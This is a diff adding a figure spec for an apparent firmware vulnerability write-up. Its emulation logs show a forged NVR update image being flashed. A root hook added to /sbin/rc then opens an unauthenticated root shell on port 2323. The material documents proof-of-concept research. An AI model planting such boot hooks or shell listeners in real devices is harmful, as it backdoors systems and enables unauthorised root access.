@@ -1,0 +1,17 @@
+{
+ "output": "image/5_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  2,
+  [
+   18,
+   20
+  ],
+  45,
+  47,
+  60
+ ],
+ "title": "Full-system QEMU: flash stage on image F ('update -local /tmp all -force', the command main-cgi issues; no NAND in QEMU), then a second VM booting the rootfs re-extracted from F: hook runs as root at boot, root shell reached through the forwarded port 2323",
+ "code": "### [E] flash stage: command main-cgi runs after 'check Program.bin success' (image F)\nStart update process: update -local /tmp all -force \nsub image count 11\nERR: open /dev/mk_mt_cmd_dev error-No such device or address\nkillall: core: no process killed\nsh: pg_ctl: not found\nkillall: postgres: no process killed\nafter encode, szUpdatePara: all  -f -w\nLaunch update cmd (chmod +x /tmp/busybox; /tmp/busybox update -local /tmp/ all  -f -w -loop)\nStart update process: update -local /tmp/ all -f -w -loop \nsub image count 11\nERR: open /dev/mk_mt_cmd_dev error-No such device or address\nkillall: daemon: no process killed\nkillall: core: no process killed\nsh: pg_ctl: not found\nkillall: postgres: no process killed\n/var/devcap/devcap.xml inexistence\nupdate uImage......\nread FileName:uImage, FileLength:2738991, FileOffset: 355655, FlashOffset:13893632\nLaunch update cmd (chmod +x /tmp/busybox; /tmp/busybox update -local /tmp/ all  -f -w -loop) failed\nupdate All.bin failed! ulRet=-1\nupdate failed! please try again!, ulRet=-1\nerr:-1!\nUpdate failed. System reboot soon...\nUpdate success. System reboot now...The system is going down NOW!\nSent SIGTERM to all processes\nSent SIGKILL to all processes\nRequesting system reboot\n\n---- second VM: rootfs re-extracted from image F, booted the same way with one virtio NIC (hostfwd 127.0.0.1 -> guest 192.168.0.13:2323); guest serial console ----\n=== B11-21 FORGED-ROOTFS BOOT BEGIN ===\n### [G] userland re-extracted from Program.forged_rootfs.bin, booted with the vendor /sbin/init\nhook script inside the image: -rwxr-xr-x    1       252 Dec 28 22:31 /usr/bin/b11_poc_hook.sh\n--- /sbin/rc, last 9 lines:\n# started by the forged update image (B11-21 PoC)\n/usr/bin/b11_poc_hook.sh &\n\nif [ -e /var/runtime/initme.sh ] \nthen\n    /var/runtime/initme.sh &\nelse\n    initme.sh &\nfi\n--- marker written by the hook at boot:\nhook ran: Uid:\t0\t0\t0\t0 kernel=6.1.0-50-armmp\n--- listener started by the hook:\ntcp        0      0 :::2323                 :::*                    LISTEN      \n--- network (for the host-side connection):\n          inet addr:192.168.0.13  Bcast:192.168.0.255  Mask:255.255.255.0\n=== B11-21 BACKDOOR READY ===\n--- hook processes after the host-side connection:\n133\n=== B11-21 FORGED-ROOTFS BOOT END ===\n\n---- host side, same VM: 127.0.0.1:39471 forwarded to guest 192.168.0.13:2323 (telnet negotiation bytes and CR stripped); no credential sent ----\nBusyBox v1.28.4 (2021-12-27 04:08:03 CST) built-in shell (ash)\nEnter 'help' for a list of built-in commands.\n\n# grep ^Uid /proc/self/status\nUid:    0       0       0       0\n# uname -r\n6.1.0-50-armmp\n# cat /.version\nPUB:B3231P46\nNEW:NVR-B3211.31.46\nINN:GNVRV300R002B11D031SP46\nBUILD:2021-12-27 04:06\n# ls -l /usr/bin/b11_poc_hook.sh /usr/bin/b11_poc_shell.sh\n-rwxr-xr-x    1       252 Dec 28 22:31 /usr/bin/b11_poc_hook.sh\n-rwxr-xr-x    1       114 Dec 28 22:31 /usr/bin/b11_poc_shell.sh\n# cat /tmp/B11-21-FORGED-ROOTFS-HOOK\nhook ran: Uid:  0       0       0       0 kernel=6.1.0-50-armmp\n# exit\n"
+}
